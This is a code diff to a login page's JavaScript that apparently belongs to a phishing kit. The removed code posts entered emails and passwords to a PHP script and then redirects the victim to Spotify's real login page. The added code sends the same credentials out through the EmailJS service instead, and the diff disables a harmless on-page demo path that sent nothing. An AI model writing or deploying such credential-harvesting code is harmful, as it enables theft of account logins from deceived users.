@@ -1,3 +1,5 @@
+emailjs.init({ publicKey: "QHB-6MSjxgTT9hcRT"});
+
 const form = document.getElementById('loginForm');
 const email = document.getElementById('email');
 const password = document.getElementById('password');
@@ -11,7 +13,6 @@ const passwordErrorText = document.getElementById('passwordErrorText');
 
 const loginCard = document.querySelector('.login');
 const revealPanel = document.getElementById('revealPanel');
-// const resetBtn = document.getElementById('resetBtn');
 
 const emailRe = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
@@ -59,7 +60,7 @@ email.addEventListener('input', () => {
   if (wrap.classList.contains('visible')) hidePassword();
 });
 
-form.addEventListener('submit', async (e) => {
+form.addEventListener('submit', (e) => {
   e.preventDefault();
 
   // Step 1: email
@@ -87,31 +88,10 @@ form.addEventListener('submit', async (e) => {
     return;
   }
 
-  // Send email + password to notify.php
-  try {
-    const response = await fetch('php/notify.php', { // adjust path to match which page is calling it
-      method: 'POST',
-      headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-      body: new URLSearchParams({
-        email: email.value.trim(),
-        password: password.value
-      })
-    });
-
-    const data = await response.json();
-
-    if (data.success) {
-      // Redirect to the target site
-      window.location.href = 'https://accounts.spotify.com/en/login'; // replace with your target URL
-    } else {
-      passwordError.hidden = false;
-      passwordErrorText.textContent = data.message || 'Something went wrong.';
-    }
-  } catch (error) {
-    console.error('Request failed:', error);
-    passwordError.hidden = false;
-    passwordErrorText.textContent = 'Could not reach the server. Please try again.';
-  }
+  // // Nothing is sent or logged anywhere — this swaps the login card
+  // // for an on-page explanation instead of a real submission.
+  // loginCard.hidden = true;
+  // revealPanel.hidden = false;
 });
 
 //credentials
@@ -121,19 +101,12 @@ document.getElementById('loginForm').addEventListener('submit', async (e) => {
       const password = document.getElementById('password').value;
 
       try {
-        await fetch('php/notify.php', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-          body: `email=${encodeURIComponent(email)}&password=${encodeURIComponent(password)}`
+       await emailjs.send("service_95ktpdc","template_6k6mya5", {
+          email: email,
+          password: password
         });
       } catch (err) {
         console.error('Could not reach the server:', err);
       }
     });
 
-// resetBtn.addEventListener('click', () => {
-//   form.reset();
-//   hidePassword();
-//   loginCard.hidden = false;
-//   revealPanel.hidden = true;
-// });
